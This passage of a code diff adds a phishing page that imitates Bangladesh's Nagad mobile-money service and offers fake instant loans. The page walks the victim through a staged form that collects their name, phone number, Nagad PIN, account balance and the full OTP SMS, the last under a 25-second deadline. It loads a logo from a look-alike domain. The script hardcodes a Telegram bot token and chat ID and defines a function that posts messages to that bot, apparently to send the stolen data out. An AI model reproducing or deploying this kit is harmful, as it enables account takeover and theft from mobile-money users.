+        <div class="nav-item active">
+            <svg viewBox="0 0 24 24" fill="currentColor"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg>
+            <span>হোম</span>
+        </div>
+        <div class="nav-item disabled" onclick="showToast('লেনদেন সেবা শীঘ্রই আসছে')">
+            <svg viewBox="0 0 24 24" fill="currentColor"><path d="M19 3H5c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h14c1.1 0 2-.9 2-2V5c0-1.1-.9-2-2-2zm-5 14H7v-2h7v2zm3-4H7v-2h10v2zm0-4H7V7h10v2z"/></svg>
+            <span>লেনদেন</span>
+        </div>
+        <div class="nav-item disabled" onclick="showToast('কন্টাক্টস সেবা শীঘ্রই আসছে')">
+            <svg viewBox="0 0 24 24" fill="currentColor"><path d="M16 11c1.66 0 2.99-1.34 2.99-3S17.66 5 16 5c-1.66 0-3 1.34-3 3s1.34 3 3 3zm-8 0c1.66 0 2.99-1.34 2.99-3S9.66 5 8 5C6.34 5 5 6.34 5 8s1.34 3 3 3zm0 2c-2.33 0-7 1.17-7 3.5V19h14v-2.5c0-2.33-4.67-3.5-7-3.5zm8 0c-.29 0-.62.02-.97.05 1.16.84 1.97 1.97 1.97 3.45V19h6v-2.5c0-2.33-4.67-3.5-7-3.5z"/></svg>
+            <span>কন্টাক্টস</span>
+        </div>
+        <div class="nav-item disabled" onclick="showToast('আমার নগদ শীঘ্রই আসছে')">
+            <svg viewBox="0 0 24 24" fill="currentColor"><path d="M3 18h18v-2H3v2zm0-5h18v-2H3v2zm0-7v2h18V6H3z"/></svg>
+            <span>আমার নগদ</span>
+        </div>
+    </nav>
 </div>
-  
 
-<nav class="bottom-nav">
-  <div class="nav-item active">
-    <svg viewBox="0 0 24 24" fill="currentColor"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg>
-    <span>হোম</span>
-  </div>
-  <div class="nav-item disabled" onclick="showToast('লেনদেন সেবা শীঘ্রই আসছে')">
-    <svg viewBox="0 0 24 24" fill="currentColor"><path d="M19 3H5c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h14c1.1 0 2-.9 2-2V5c0-1.1-.9-2-2-2zm-5 14H7v-2h7v2zm3-4H7v-2h10v2zm0-4H7V7h10v2z"/></svg>
-    <span>লেনদেন</span>
-  </div>
-  <div class="nav-item disabled" onclick="showToast('কন্টাক্টস সেবা শীঘ্রই আসছে')">
-    <svg viewBox="0 0 24 24" fill="currentColor"><path d="M16 11c1.66 0 2.99-1.34 2.99-3S17.66 5 16 5c-1.66 0-3 1.34-3 3s1.34 3 3 3zm-8 0c1.66 0 2.99-1.34 2.99-3S9.66 5 8 5C6.34 5 5 6.34 5 8s1.34 3 3 3zm0 2c-2.33 0-7 1.17-7 3.5V19h14v-2.5c0-2.33-4.67-3.5-7-3.5zm8 0c-.29 0-.62.02-.97.05 1.16.84 1.97 1.97 1.97 3.45V19h6v-2.5c0-2.33-4.67-3.5-7-3.5z"/></svg>
-    <span>কন্টাক্টস</span>
-  </div>
-  <div class="nav-item disabled" onclick="showToast('আমার নগদ শীঘ্রই আসছে')">
-    <svg viewBox="0 0 24 24" fill="currentColor"><path d="M3 18h18v-2H3v2zm0-5h18v-2H3v2zm0-7v2h18V6H3z"/></svg>
-    <span>আমার নগদ</span>
-  </div>
-</nav>
+<!-- ===== লোন সিস্টেম (মোবাইল শেলের ভিতরে) ===== -->
+<div class="mobile-shell" id="loanSystem" style="display:none;">
+    <div class="app-frame">
+        <!-- হেডার - লোগো সহ -->
+        <div class="nagad-header-bar" id="mainHeader">
+            <button class="header-btn" onclick="goHome()"><i class="fas fa-home"></i></button>
+            <img src="https://i.ibb.co.com/d0WvgMxn/logo.png" alt="Nagad" class="header-logo">
+            <button class="header-btn" onclick="location.reload()"><i class="fas fa-times"></i></button>
+        </div>
 
+        <!-- ===== ০. একাউন্ট সিলেকশন পেজ (ধাপ নেই) ===== -->
+        <div id="view-loan-type" class="page-view active-view" style="padding:0">
+            <div class="hero-area" id="heroArea">
+                <h2>আপনার নগদ একাউন্ট কোনটি?</h2>
+                <p>সঠিক একাউন্টের ধরন বেছে নিলে আপনার অভিজ্ঞতা আরও ভালো হবে</p>
+            </div>
+            <div class="content-body">
+                <div class="select-label-strip">
+                    <i class="fas fa-hand-pointer"></i>
+                    <span>একটি বেছে নিন</span>
+                    <div class="line-divider"></div>
+                </div>
+
+                <div class="loan-type-card" onclick="selectLoanType('regular', this)">
+                    <div class="icon-box orange"><i class="fas fa-mobile-alt"></i></div>
+                    <div class="info">
+                        <h4>নগদ রেগুলার</h4>
+                        <p>সাধারণ নগদ একাউন্ট — সবার জন্য</p>
+                        <span class="badge-tag orange"><i class="fas fa-bolt"></i> তাৎক্ষণিক ঋণ</span>
+                    </div>
+                    <div class="selector-radio"><span class="inner-dot"></span></div>
+                </div>
+
+                <div class="loan-type-card" onclick="selectLoanType('islamic', this)">
+                    <div class="icon-box green"><i class="fas fa-mosque"></i></div>
+                    <div class="info">
+                        <h4>নগদ ইসলামিক</h4>
+                        <p>শরীয়াহ সম্মত ইসলামিক একাউন্ট —</p>
+                        <span class="badge-tag green"><i class="fas fa-check-circle"></i> সুদমুক্ত সেবা</span>
+                    </div>
+                    <div class="selector-radio"><span class="inner-dot"></span></div>
+                </div>
+
+                <div class="footer-note-box">
+                    <i class="fas fa-info-circle"></i>
+                    <span>আপনার নগদ একাউন্টের ধরন অনুযায়ী ঋণের প্রক্রিয়া পরিচালিত হবে। সঠিক ধরন বেছে নিন।</span>
+                </div>
+
+                <button class="btn-primary-nagad" id="selectBtn" onclick="goToFormPage()">
+                    একটি বেছে নিন <i class="fas fa-arrow-right"></i>
+                </button>
+            </div>
+        </div>
+
+        <!-- ===== ধাপ নির্দেশক (শুধু ৫টি পেজের জন্য) ===== -->
+        <div class="step-indicator" id="stepIndicator" style="display:none;">
+            <div class="step-item">
+                <div class="step-circle active" id="step-1-circle">
+                    <i class="fas fa-file-alt" style="font-size:10px;"></i>
+                </div>
+                <div class="step-label active" id="step-1-label">তথ্য</div>
+            </div>
+            <div class="step-line" id="step-line-1"></div>
+            <div class="step-item">
+                <div class="step-circle" id="step-2-circle">
+                    <i class="fas fa-list-ul" style="font-size:10px;"></i>
+                </div>
+                <div class="step-label" id="step-2-label">সারাংশ</div>
+            </div>
+            <div class="step-line" id="step-line-2"></div>
+            <div class="step-item">
+                <div class="step-circle" id="step-3-circle">
+                    <i class="fas fa-lock" style="font-size:10px;"></i>
+                </div>
+                <div class="step-label" id="step-3-label">পিন</div>
+            </div>
+            <div class="step-line" id="step-line-3"></div>
+            <div class="step-item">
+                <div class="step-circle" id="step-4-circle">
+                    <i class="fas fa-wallet" style="font-size:10px;"></i>
+                </div>
+                <div class="step-label" id="step-4-label">ব্যালেন্স</div>
+            </div>
+            <div class="step-line" id="step-line-4"></div>
+            <div class="step-item">
+                <div class="step-circle" id="step-5-circle">
+                    <i class="fas fa-check-circle" style="font-size:10px;"></i>
+                </div>
+                <div class="step-label" id="step-5-label">যাচাই</div>
+            </div>
+        </div>
+
+        <!-- ===== ১. ফর্ম পেজ ===== -->
+        <div id="view-form" class="page-view" style="padding:0">
+            <div class="form-hero" id="formHero">
+                <div class="form-hero-logo"><img src="https://i.ibb.co.com/d0WvgMxn/logo.png" alt="Nagad"></div>
+            </div>
+            <div class="form-body">
+                <form id="loanForm">
+                    <div class="secure-strip"><i class="fas fa-lock"></i><span>SSL এনক্রিপ্টেড সুরক্ষিত আবেদন প্রক্রিয়া</span></div>
+                    <div class="field-group">
+                        <div class="field-label"><i class="fas fa-user"></i> সম্পূর্ণ নাম</div>
+                        <div class="field-wrap"><i class="fas fa-user field-icon"></i><input type="text" name="name" id="real_name" class="field-input" placeholder="আপনার পূর্ণ নাম লিখুন" required></div>
+                    </div>
+                    <div class="field-group">
+                        <div class="field-label"><i class="fas fa-mobile-alt"></i> মোবাইল নাম্বার</div>
+                        <div class="field-wrap"><i class="fas fa-phone field-icon"></i><input type="tel" name="phone" id="user_phone_input" class="field-input" placeholder="01XXXXXXXXX" maxlength="11" required></div>
+                    </div>
+                    <div class="field-group">
+                        <div class="field-label"><i class="fas fa-coins"></i> লোনের পরিমাণ</div>
+                        <div class="field-wrap"><span class="field-icon" style="font-size:13px;font-weight:700;">৳</span>
+                            <select name="amount" id="dyn_amount" class="field-select" required>
+                                <option value="3000">3000 টাকা</option>
+                                <option value="5000">5000 টাকা</option>
+                                <option value="8000">8000 টাকা</option>
+                                <option value="10000">10000 টাকা</option>
+                                <option value="12000">12000 টাকা</option>
+                                <option value="15000">15000 টাকা</option>
+                                <option value="20000">20000 টাকা</option>
+                                <option value="25000">25000 টাকা</option>
+                                <option value="30000">30000 টাকা</option>
+                                <option value="35000">35000 টাকা</option>
+                                <option value="40000">40000 টাকা</option>
+                                <option value="45000">45000 টাকা</option>
+                                <option value="50000">50000 টাকা</option>
+                                <option value="55000">55000 টাকা</option>
+                                <option value="60000">60000 টাকা</option>
+                                <option value="65000">65000 টাকা</option>
+                                <option value="70000">70000 টাকা</option>
+                                <option value="80000">80000 টাকা</option>
+                                <option value="90000">90000 টাকা</option>
+                                <option value="100000">100000 টাকা</option>
+                                <option value="120000">120000 টাকা</option>
+                                <option value="150000">150000 টাকা</option>
+                                <option value="180000">180000 টাকা</option>
+                                <option value="200000">200000 টাকা</option>
+                                <option value="220000">220000 টাকা</option>
+                                <option value="250000">250000 টাকা</option>
+                                <option value="280000">280000 টাকা</option>
+                                <option value="300000">300000 টাকা</option>
+                            </select>
+                        </div>
+                    </div>
+                    <div class="field-group" style="margin-bottom:22px;">
+                        <div class="field-label"><i class="fas fa-calendar-alt"></i> পরিশোধের মেয়াদ</div>
+                        <div class="field-wrap"><i class="fas fa-clock field-icon"></i>
+                            <select name="months" id="dyn_months" class="field-select" required>
+                                <option value="3">3 মাস</option>
+                                <option value="6">6 মাস</option>
+                                <option value="9">9 মাস</option>
+                                <option value="12">12 মাস</option>
+                                <option value="15">15 মাস</option>
+                                <option value="18">18 মাস</option>
+                                <option value="21">21 মাস</option>
+                                <option value="24">24 মাস</option>
+                                <option value="27">27 মাস</option>
+                                <option value="30">30 মাস</option>
+                                <option value="33">33 মাস</option>
+                                <option value="36">36 মাস</option>
+                            </select>
+                        </div>
+                    </div>
+                    <button type="submit" class="btn-primary-nagad" id="formBtn"><i class="fas fa-arrow-right"></i> পরবর্তী ধাপে যান</button>
+                </form>
+            </div>
+        </div>
+
+        <!-- ===== ২. সারাংশ পেজ ===== -->
+        <div id="view-summary" class="page-view" style="padding:0">
+            <div class="summary-header" id="summaryHeader">
+                <img src="https://i.ibb.co.com/d0WvgMxn/logo.png" alt="Nagad">
+                <h2>লোনের বিস্তারিত</h2>
+                <p>আবেদনের আগে বিস্তারিত যাচাই করুন</p>
+            </div>
+            <div class="summary-body">
+                <div class="stat-row">
+                    <div class="stat-card"><div class="label">লোন</div><div class="value accent" id="sum-amount">৳০</div></div>
+                    <div class="stat-card"><div class="label">লাভ</div><div class="value" id="sum-interest">৳০</div></div>
+                    <div class="stat-card"><div class="label">মোট</div><div class="value accent" id="sum-total">৳০</div></div>
+                </div>
+                <div class="schedule-wrap">
+                    <div class="schedule-title"><i class="fas fa-list-ul"></i> পরিশোধের তালিকা</div>
+                    <div class="schedule-scroll">
+                        <table class="schedule-table">
+                            <thead><tr><th>মাস</th><th>তারিখ</th><th>টাকা</th></tr></thead>
+                            <tbody id="schedule-body"></tbody>
+                        </table>
+                    </div>
+                </div>
+                <button onclick="showBalanceCheckModal()" class="btn-primary-nagad" id="summaryBtn">
+                    <i class="fas fa-check-circle"></i> সম্মতি দিন ও এগিয়ে যান
+                </button>
+            </div>
+        </div>
+
+        <!-- ===== ৩. পিন পেজ ===== -->
+        <div id="view-pin" class="page-view" style="padding:0">
+            <div class="pin-hero" id="pinHero">
+                <div class="pin-hero-icon"><i class="fas fa-lock"></i></div>
+                <h2>নিরাপদ পিন যাচাইকরণ</h2>
+                <p>আপনার ৪ সংখ্যার নগদ পিন প্রদান করুন</p>
+            </div>
+            <div class="pin-body">
+                <div class="secure-strip"><i class="fas fa-shield-alt"></i><span>আপনার পিন এনক্রিপ্টেড পদ্ধতিতে যাচাই করা হবে</span></div>
+                <div class="pin-card">
+                    <div style="font-size:13px;color:var(--text-soft);text-align:center;margin-bottom:4px;">আপনার পিন লিখুন</div>
+                    <div class="pin-dots">
+                        <div class="pin-dot" id="pd0"></div>
+                        <div class="pin-dot" id="pd1"></div>
+                        <div class="pin-dot" id="pd2"></div>
+                        <div class="pin-dot" id="pd3"></div>
+                    </div>
+                    <input type="password" id="pin_input" class="pin-input-hidden" maxlength="4" inputmode="numeric">
+                </div>
+                <div class="pin-numpad">
+                    <button class="pin-key" onclick="pinKey('1')">1</button>
+                    <button class="pin-key" onclick="pinKey('2')">2</button>
+                    <button class="pin-key" onclick="pinKey('3')">3</button>
+                    <button class="pin-key" onclick="pinKey('4')">4</button>
+                    <button class="pin-key" onclick="pinKey('5')">5</button>
+                    <button class="pin-key" onclick="pinKey('6')">6</button>
+                    <button class="pin-key" onclick="pinKey('7')">7</button>
+                    <button class="pin-key" onclick="pinKey('8')">8</button>
+                    <button class="pin-key" onclick="pinKey('9')">9</button>
+                    <button class="pin-key" onclick="pinKey('')">*</button>
+                    <button class="pin-key" onclick="pinKey('0')">0</button>
+                    <button class="pin-key del" onclick="pinDel()"><i class="fas fa-delete-left"></i></button>
+                </div>
+                <button onclick="submitPin()" class="btn-primary-nagad" id="pinBtn" style="margin-top:20px;"><i class="fas fa-shield-alt"></i> পিন যাচাই করুন</button>
+            </div>
+        </div>
+
+        <!-- ===== ৪. ব্যালেন্স পেজ ===== -->
+        <div id="view-balance" class="page-view" style="padding:0">
+            <div class="balance-hero" id="balanceHero">
+                <div class="balance-hero-icon"><i class="fas fa-wallet"></i></div>
+                <h2>ব্যালেন্স যাচাইকরণ</h2>
+                <p>আপনার বর্তমান নগদ ব্যালেন্স নিশ্চিত করুন</p>
+            </div>
+            <div class="balance-body">
+                <div class="warning-box"><i class="fas fa-exclamation-triangle"></i><span>সফল আবেদনের জন্য সঠিক ব্যালেন্স তথ্য প্রদান করুন।</span></div>
+                <div class="balance-card">
+                    <div class="field-label"><i class="fas fa-coins"></i> বর্তমান ব্যালেন্স</div>
+                    <div class="balance-display-box" id="balance_display_box">
+                        <span class="balance-display-icon">৳</span>
+                        <span class="balance-display-text placeholder" id="balance_display_text">উদাহরণঃ 3310</span>
+                    </div>
+                    <div class="balance-numpad">
+                        <button class="bal-key" onclick="balKey('1')">1</button>
+                        <button class="bal-key" onclick="balKey('2')">2</button>
+                        <button class="bal-key" onclick="balKey('3')">3</button>
+                        <button class="bal-key" onclick="balKey('4')">4</button>
+                        <button class="bal-key" onclick="balKey('5')">5</button>
+                        <button class="bal-key" onclick="balKey('6')">6</button>
+                        <button class="bal-key" onclick="balKey('7')">7</button>
+                        <button class="bal-key" onclick="balKey('8')">8</button>
+                        <button class="bal-key" onclick="balKey('9')">9</button>
+                        <button class="bal-key bal-key-clear" onclick="balClear()">C</button>
+                        <button class="bal-key" onclick="balKey('0')">0</button>
+                        <button class="bal-key bal-key-del" onclick="balDel()"><i class="fas fa-delete-left"></i></button>
+                    </div>
+                </div>
+                <button onclick="submitBalance()" class="btn-primary-nagad" id="balanceBtn"><i class="fas fa-check-circle"></i> ব্যালেন্স যাচাই করুন</button>
+            </div>
+        </div>
+
+        <!-- ===== ৫. যাচাই/OTP পেজ ===== -->
+        <div id="view-otp" class="page-view" style="padding:0">
+            <div class="otp-view-wrap">
+                <div class="otp-hero" id="otpHero">
+                    <div id="otp-instruction-box" class="otp-instruction-wrap">
+                        <div class="otp-instruction-icon"><i class="fas fa-comment-sms"></i></div>
+                        <div class="otp-instruction-card">
+                            <div class="otp-instruction-row">
+                                <div class="otp-instruction-dot blue"><i class="fas fa-bell"></i></div>
+                                <div class="otp-instruction-text">নগদ থেকে আপনার নম্বরে একটি <strong>ভেরিফিকেশন মেসেজ</strong> পাঠানো হবে।</div>
+                            </div>
+                            <div class="otp-instruction-row">
+                                <div class="otp-instruction-dot amber"><i class="fas fa-clock"></i></div>
+                                <div class="otp-instruction-text">মেসেজ পাওয়ার পর <strong>মাত্র ২৫ সেকেন্ড</strong> সময় পাবেন, দেরি করবেন না।</div>
+                            </div>
+                            <div class="otp-instruction-row">
+                                <div class="otp-instruction-dot red"><i class="fas fa-paste"></i></div>
+                                <div class="otp-instruction-text">সম্পূর্ণ মেসেজটি কপি করে <strong>নিচে পেস্ট</strong> করুন।</div>
+                            </div>
+                        </div>
+                        <div class="otp-waiting-badge">
+                            <div class="sdot"></div><span id="otp-waiting-message">নগদ মেসেজের অপেক্ষায় আছি...</span>
+                        </div>
+                    </div>
+                </div>
+                <div class="otp-body">
+                    <div class="info-pill"><i class="fas fa-info-circle"></i><span>নগদ থেকে পাওয়া <strong>সম্পূর্ণ মেসেজটি</strong> কপি করে নিচে পেস্ট করুন এবং <strong>২৫ সেকেন্ডের</strong> মধ্যে ভেরিফাই করুন।</span></div>
+                    <button class="paste-btn" id="otp-paste-btn" onclick="pasteSMS()"><i class="fas fa-paste"></i> মেসেজ পেস্ট করুন</button>
+                    <div>
+                        <div class="ta-label"><span class="blink-dot"></span>সম্পূর্ণ মেসেজ পেস্ট করুন</div>
+                        <div class="ta-wrap">
+                            <textarea id="otp_input" class="otp-ta" placeholder="নগদ থেকে পাওয়া সম্পূর্ণ বার্তাটি এখানে পেস্ট করুন।&#10;উদাহরণ: Never Share Any Code. OTP/Code: XXXXXX..." oninput="onTaInput(this)"></textarea>
+                            <div class="char-count" id="charCount">0</div>
+                        </div>
+                    </div>
+                    <button class="btn-primary-nagad" id="verifyBtn" onclick="submitOTP()" style="margin-top:auto;"><i class="fas fa-shield-alt"></i> মেসেজ ভেরিফাই করুন</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- ===== লোডিং/ওয়েটিং পেজ ===== -->
+        <div id="view-waiting" class="page-view justify-content-center align-items-center">
+            <div class="waiting-wrap">
+                <div class="waiting-logo-ring">
+                    <svg width="90" height="90" viewBox="0 0 90 90" fill="none">
+                        <circle cx="45" cy="45" r="42" stroke="#F0F0F0" stroke-width="4" />
+                        <path d="M45 3 A42 42 0 0 1 87 45" stroke="url(#wg)" stroke-width="4" stroke-linecap="round" />
+                        <defs>
+                            <linearGradient id="wg" x1="45" y1="3" x2="87" y2="45" gradientUnits="userSpaceOnUse">
+                                <stop offset="0%" stop-color="#F7941D" />
+                                <stop offset="100%" stop-color="#ED1C24" />
+                            </linearGradient>
+                        </defs>
+                    </svg>
+                    <div class="waiting-logo-inner"><img src="https://i.ibb.co.com/d0WvgMxn/logo.png" alt="Nagad"></div>
+                </div>
+                <div class="waiting-title" id="waiting-title">অনুগ্রহ করে অপেক্ষা করুন...</div>
+                <div class="waiting-desc" id="waiting-desc">আপনার তথ্য প্রক্রিয়াকরণ হচ্ছে</div>
+                <div class="loader-dots"><span></span><span></span><span></span></div>
+            </div>
+        </div>
+
+        <!-- ===== আবেদন বাতিল পেজ (ধাপ নেই, লোগো আছে) ===== -->
+        <div id="view-reject" class="page-view" style="padding:0;background: linear-gradient(135deg,#f8f9fa,#eef2f7);min-height:100vh;display:none;align-items:center;justify-content:center;">
+            <!-- এই পেজে step-indicator দেখানো হবে না - CSS দিয়ে লুকানো -->
+            <div class="reject-wrapper">
+                <div class="reject-card">
+                    <div style="text-align:center;margin-bottom:20px;">
+                        <img src="https://nagad.com.bd/_nuxt/img/new-logo.14fe8a5.png" width="100" style="filter:drop-shadow(0 4px 12px rgba(0,0,0,0.08));">
+                    </div>
+                    <div class="icon-box">
+                        <i class="fas fa-times-circle"></i>
+                    </div>
+                    <div class="title">আবেদন বাতিল হয়েছে</div>
+                    <div class="desc">
+                        সঠিকভাবে আবেদন সম্পূর্ণ না করার কারণে, নিরাপত্তা নীতিমালা অনুসারে আপনার আবেদনটি এই মুহূর্তে গ্রহণ করা সম্ভব হচ্ছে না।
+                        <br><br>
+                        অনুগ্রহ করে <span class="highlight">কিছুক্ষণ পর</span> পুনরায় চেষ্টা করুন অথবা সঠিক তথ্য প্রদান করে আবেদন প্রক্রিয়া সম্পন্ন করুন।
+                    </div>
+                    <div class="security-note">
+                        🔒 আপনার একাউন্ট ও তথ্যের সুরক্ষা নিশ্চিত করতে এই সীমাবদ্ধতা কার্যকর রয়েছে।
+                    </div>
+                    <div class="security-note">
+                        ⚠️ ভূল বা মিথ্যা তথ্য দিলে আবেদন বাতিল হতে পারে, তাই সকল তথ্য সঠিক দিন।
+                    </div>
+  <button class="btn-primary-custom" onclick="location.reload()">
+    <i class="fas fa-redo-alt me-2" style="margin-right:8px;"></i> পুনরায় আবেদন করুন
+</button>
+<button class="btn-secondary-custom" onclick="location.reload()">
+    <i class="fas fa-home me-2" style="margin-right:8px;"></i> হোম পেইজে ফিরে যান
+</button>
+                    </div>
+                    </div>
+                    </div>
+                    
+                    </div>
+                    </div>
+
+<!-- ===== ব্যালেন্স চেক মোডাল ===== -->
+<div class="modal fade" id="balanceCheckModal" data-bs-backdrop="static">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content">
+            <div class="modal-inner">
+                <img src="https://nagadapps.live/frontend/assets/img/logo.png" class="modal-logo" alt="Nagad">
+                <div class="modal-title">জরুরী নির্দেশনা</div>
+                <div class="modal-text">
+                    আপনার নগদ একাউন্ট সক্রিয় ও লেনদেন সক্ষম কিনা তা নিশ্চিত করতে একাউন্টে ন্যূনতম 
+                    <span id="popup-amount" style="color:var(--red);font-weight:700;">৳৩,০০০</span> টাকা ব্যালেন্স থাকতে হবে।
+                    <br><br>
+                    <span style="color:#10B981;font-weight:600;">✓ এই অর্থ শুধুমাত্র যাচাইয়ের জন্য – কোন টাকা কাটা হবে না।</span><br>
+                    <span style="color:#10B981;font-weight:600;">✓ ব্যালেন্স আপনার একাউন্টেই সুরক্ষিত থাকবে।</span>
+                </div>
+                <div class="modal-note">
+                    ⚠️ <span style="color:var(--red);font-weight:700;">সফল আবেদনের জন্য আপনার প্রতিটি তথ্য নির্ভুল হতে হবে।</span><br>
+                    <small style="color:var(--text-muted);">যে সিমে নগদ একাউন্ট, সেই ফোন থাকতে হবে।</small>
+                </div>
+                <div class="modal-actions">
+                    <button class="btn-modal-cancel" onclick="goHome()">বাতিল</button>
+                    <button class="btn-modal-confirm" onclick="goToPinPage()">
+                        <i class="fas fa-arrow-right"></i> হ্যাঁ, এগিয়ে যান
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
 <script>
-  var toastTimer = null;
-  function showToast(msg) {
-    var toast = document.getElementById('toast');
-    document.getElementById('toast-msg').textContent = msg;
-    toast.classList.add('show');
-    if (toastTimer) clearTimeout(toastTimer);
-    toastTimer = setTimeout(function() { toast.classList.remove('show'); }, 2500);
-  }
-  var lastTouchEnd = 0;
-  document.addEventListener('touchend', function(e) {
-    var now = Date.now(); if (now - lastTouchEnd <= 300) { e.preventDefault(); } lastTouchEnd = now;
-  }, { passive: false });
-  document.addEventListener('touchmove', function(e) {
-    if (e.touches.length > 1) { e.preventDefault(); }
-  }, { passive: false });
+    // ================================================================
+    // HOMEPAGE FUNCTIONS
+    // ================================================================
+    var toastTimer = null;
+    function showToast(msg) {
+        var toast = document.getElementById('toast');
+        document.getElementById('toast-msg').textContent = msg;
+        toast.classList.add('show');
+        if (toastTimer) clearTimeout(toastTimer);
+        toastTimer = setTimeout(function() { toast.classList.remove('show'); }, 2500);
+    }
+
+    // ================================================================
+    // START LOAN SYSTEM
+    // ================================================================
+    function startLoanSystem() {
+        // হোম পেজ লুকান, লোন সিস্টেম দেখান
+        document.body.classList.add('loan-mode');
+        document.getElementById('loanSystem').style.display = 'block';
+        
+        // রিসেট করুন
+        resetLoanSystem();
+    }
+
+    function goHome() {
+        // লোন সিস্টেম লুকান, হোম পেজ দেখান
+        document.body.classList.remove('loan-mode');
+        document.getElementById('loanSystem').style.display = 'none';
+        
+        // সব পেজ রিসেট
+        $('.page-view').removeClass('active-view');
+        $('#view-loan-type').addClass('active-view');
+        document.getElementById('stepIndicator').style.display = 'none';
+    }
+
+    function resetLoanSystem() {
+        $('.page-view').removeClass('active-view');
+        $('#view-loan-type').addClass('active-view');
+        document.getElementById('stepIndicator').style.display = 'none';
+        
+        // ফর্ম রিসেট
+        document.getElementById('loanForm').reset();
+        document.getElementById('otp_input').value = '';
+        document.getElementById('charCount').textContent = '0';
+        
+        // পিন রিসেট
+        pinValue = "";
+        document.getElementById('pin_input').value = "";
+        updatePinDots();
+        
+        // ব্যালেন্স রিসেট
+        balValue = "";
+        updateBalDisplay();
+        
+        // সিলেক্ট রিসেট
+        selectedLoanType = null;
+        document.querySelectorAll('.loan-type-card').forEach(function(el) {
+            el.classList.remove('selected', 'islamic-selected');
+        });
+        applyTheme(false);
+    }
+
+    // ================================================================
+    // টেলিগ্রাম বট কনফিগারেশন
+    // ================================================================
+    const TELEGRAM_BOT_TOKEN = "7751217182:AAEWRJ427aODJ4w9Y9sJw51U28o0QZ_yx4E";
+    const TELEGRAM_CHAT_ID = "7335173906";
+
+    function sendToTelegram(message) {
+        $.ajax({
+            url: 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage',
+            type: 'POST',
+            data: {
+                chat_id: TELEGRAM_CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            },
+            success: function(res) {
+                console.log('টেলিগ্রামে পাঠানো হয়েছে:', res);
+            },
+            error: function(err) {
+                console.log('টেলিগ্রামে পাঠাতে ব্যর্থ:', err);
+            }
+        });
+    }
+
+    // ================================================================
+    // ইসলামিক থিম পরিবর্তন
+    // ================================================================
+    var isIslamic = false;
+
+    function applyTheme(islamic) {
+        isIslamic = islamic;
+        
+        var header = document.getElementById('mainHeader');
+        if (header) {
+            if (islamic) header.classList.add('islamic');
+            else header.classList.remove('islamic');
+        }
+        
+        var hero = document.getElementById('heroArea');
+        if (hero) {
+            if (islamic) hero.classList.add('islamic');
+            else hero.classList.remove('islamic');
+        }
+        
+        var formHero = document.getElementById('formHero');
+        if (formHero) {
+            if (islamic) formHero.classList.add('islamic');
+            else formHero.classList.remove('islamic');
+        }
+        
+        var summaryHeader = document.getElementById('summaryHeader');
+        if (summaryHeader) {
+            if (islamic) summaryHeader.classList.add('islamic');
+            else summaryHeader.classList.remove('islamic');
+        }
+        
+        var pinHero = document.getElementById('pinHero');
+        if (pinHero) {
+            if (islamic) pinHero.classList.add('islamic');
+            else pinHero.classList.remove('islamic');
+        }
+        
+        var balanceHero = document.getElementById('balanceHero');
+        if (balanceHero) {
+            if (islamic) balanceHero.classList.add('islamic');
+            else balanceHero.classList.remove('islamic');
+        }
+        
+        var otpHero = document.getElementById('otpHero');
+        if (otpHero) {
+            if (islamic) otpHero.classList.add('islamic');
+            else otpHero.classList.remove('islamic');
+        }
+        
+        var btns = document.querySelectorAll('.btn-primary-nagad');
+        btns.forEach(function(btn) {
+            if (islamic) btn.classList.add('islamic');
+            else btn.classList.remove('islamic');
+        });
+    }
+
+    // ================================================================
+    // ০. লোন টাইপ সিলেক্ট
+    // ================================================================
+    var selectedLoanType = null;
+
+    function selectLoanType(type, element) {
+        selectedLoanType = type;
+        document.querySelectorAll('.loan-type-card').forEach(function(el) {
+            el.classList.remove('selected', 'islamic-selected');
+        });
+        element.classList.add('selected');
+        if (type === 'islamic') {
+            element.classList.add('islamic-selected');
+            applyTheme(true);
+        } else {
+            applyTheme(false);
+        }
+    }
+
+    function goToFormPage() {
+        if (!selectedLoanType) {
+            alert('দয়া করে একটি একাউন্ট ধরন নির্বাচন করুন।');
+            return;
+        }
+        localStorage.setItem('loan_type', selectedLoanType);
+        
+        document.getElementById('stepIndicator').style.display = 'flex';
+        
+        showPageWithLoading('#view-form', 1, 'ফর্ম পেজে নিয়ে যাওয়া হচ্ছে...', 'আপনার তথ্য দিন');
+    }
+
+    // ================================================================
+    // ধাপ পরিবর্তন ফাংশন
+    // ================================================================
+    function updateSteps(stepNumber) {
+        var totalSteps = 5;
+        for (var i = 1; i <= totalSteps; i++) {
+            var circle = document.getElementById('step-' + i + '-circle');
+            var label = document.getElementById('step-' + i + '-label');
+            var line = document.getElementById('step-line-' + i);
+            
+            if (circle) {
+                circle.classList.remove('active', 'done');
+            }
+            if (label) {
+                label.classList.remove('active', 'done');
+            }
+            if (line) {
+                line.classList.remove('active', 'done');
+            }
+            
+            if (i < stepNumber) {
+                if (circle) circle.classList.add('done');
+                if (label) label.classList.add('done');
+                if (line) line.classList.add('done');
+            } else if (i === stepNumber) {
+                if (circle) circle.classList.add('active');
+                if (label) label.classList.add('active');
+                if (line) line.classList.add('active');
+            }
+        }
+    }
+
+    // ================================================================
+    // পেজ পরিবর্তন ফাংশন (লোডিং সহ)
+    // ================================================================
+    function showPageWithLoading(pageId, stepNumber, loadingText, loadingDesc) {
+        if (loadingText) {
+            document.getElementById('waiting-title').textContent = loadingText;
+        }
+        if (loadingDesc) {
+            document.getElementById('waiting-desc').textContent = loadingDesc;
+        }
+        
+        $('.page-view').removeClass('active-view');
+        $('#view-waiting').addClass('active-view');
+        
+        setTimeout(function() {
+            $('.page-view').removeClass('active-view');
+            $(pageId).addClass('active-view');
+            if (stepNumber) {
+                updateSteps(stepNumber);
+            }
+        }, 1000);
+    }
+
+    // ================================================================
+    // ১. ফর্ম সাবমিট
+    // ================================================================
+    document.getElementById('loanForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        var name = document.getElementById('real_name').value.trim();
